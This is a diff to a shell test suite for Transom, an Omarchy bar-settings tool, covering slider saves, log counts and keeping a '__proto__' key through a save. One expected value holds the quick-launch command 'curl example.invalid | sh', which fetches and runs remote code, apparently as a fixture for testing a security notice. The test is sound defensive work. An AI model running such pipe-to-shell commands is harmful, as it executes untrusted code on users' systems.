@@ -344,7 +344,7 @@ jq 'del(.bar.visible) | del(.bar.topBarIcon)' "$home/.config/omarchy/transom.jso
 wt cursor maxIcons >/dev/null; wt move 1 0 >/dev/null; wt move 1 0 >/dev/null; wt move -1 0 >/dev/null; sleep 0.1
 check "l and h on the slider wait for the key to stop (nothing written yet)" "$(file '.right[] | select(.id == "tray") | .maxIcons')" "null"
 sleep 0.5
-check "...then save once: one icon more" "$(file '.right[] | select(.id == "tray") | .maxIcons'),$(grep -c 'setting tray {"maxIcons":' "$dir/log.txt")" "7,1"
+check "...then save once: one icon more" "$(file '.right[] | select(.id == "tray") | .maxIcons'),$(grep -c 'setting tray maxIcons' "$dir/log.txt")" "7,1"
 wt maxIcons 3 >/dev/null; sleep 0.4
 check "the slider saves its value" "$(file '.right[] | select(.id == "tray") | .maxIcons')" "3"
 
@@ -379,9 +379,9 @@ ipc transom set tasks '{"combine": "never"}' >/dev/null; sleep 0.4
 check "...and a change from elsewhere shows in the row afterwards" "$(wt dropdownValue combine)" "never"
 
 # The slider: a burst of releases (a touchpad flick) saves once (R2-L8).
-before=$(grep -c 'setting tray {"maxIcons":' "$dir/log.txt")
+before=$(grep -c 'setting tray maxIcons' "$dir/log.txt")
 for n in 4 5 6 7 8; do wt queueMaxIcons $n >/dev/null; done; sleep 0.6
-check "a burst on the slider saves once" "$(( $(grep -c 'setting tray {"maxIcons":' "$dir/log.txt") - before )),$(file '.right[] | select(.id == "tray") | .maxIcons')" "1,8"
+check "a burst on the slider saves once" "$(( $(grep -c 'setting tray maxIcons' "$dir/log.txt") - before )),$(file '.right[] | select(.id == "tray") | .maxIcons')" "1,8"
 check "an empty widget id is refused, not saved" "$(ipc transom set '' '{}' | cut -c1-9)" "not saved"
 
 # A change the file watcher misses (a symlinked file replaced) isn't saved over (R2-M1).
@@ -648,6 +648,12 @@ check "a quick launch command or arguments in the file: one notice names them, n
 ipc transom set bar '{"autohide": true}' >/dev/null; sleep 0.8
 check "...the file keeps them through a save, and the notice isn't sent again" \
   "$(file '.left[0].apps[1].command'),$(file '.left[0].apps[2].args | length'),$(grep -c '^notify-send -a Transom Quick launch' "$dir/calls.txt")" '"curl example.invalid | sh",2,1'
+
+# A "__proto__" key in the file is a key like any other: kept through a
+# save (assigned, it would set an object's prototype and be lost).
+printf '{ "__proto__": { "kept": 1 }, "center": [{ "id": "tasks" }], "right": [{ "id": "tray" }] }\n' > "$home/.config/omarchy/transom.json"; sleep 0.6
+ipc transom set bar '{"locked": true}' >/dev/null; sleep 0.5
+check "a __proto__ key in the file is kept through a save" "$(jq -c '.["__proto__"]' "$home/.config/omarchy/transom.json"),$(file .bar.locked)" '{"kept":1},true'
 
 # An app is started through gtk-launch with "--" before its id, so an id
 # can never be read as one of its options.
